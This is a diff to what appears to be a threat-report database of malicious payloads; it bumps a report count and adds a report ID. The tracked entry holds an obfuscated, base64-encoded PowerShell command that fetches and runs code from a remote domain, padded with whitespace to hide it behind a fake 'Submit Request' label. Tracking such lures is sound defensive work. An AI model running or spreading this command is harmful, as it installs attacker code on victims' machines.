@@ -924,9 +924,9 @@
   {
     "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
     "DistinctPayloadCount": 1,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
-    "LastSeen": "2026-12-16T00:36:31.306000+00:00",
+    "LastSeen": "2026-12-16T07:16:39.490000+00:00",
     "ReportIds": [
       "cmxntlacc13iy0omlcqxlfkvk",
       "cmxo26n9b15ah0omlmbma8jo7",
@@ -934,7 +934,8 @@
       "cmxo5byjt15pe0omln1hv5gd8",
       "cmxo6me6p15si0oml1g7ho1dx",
       "cmxo7gvm015tn0omlktoa0zzj",
-      "cmxpeh1mg004k0omlglex193p"
+      "cmxpeh1mg004k0omlglex193p",
+      "cmxpsrmgl010w0omli7ev98cp"
     ],
     "PayloadExamples": [
       "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
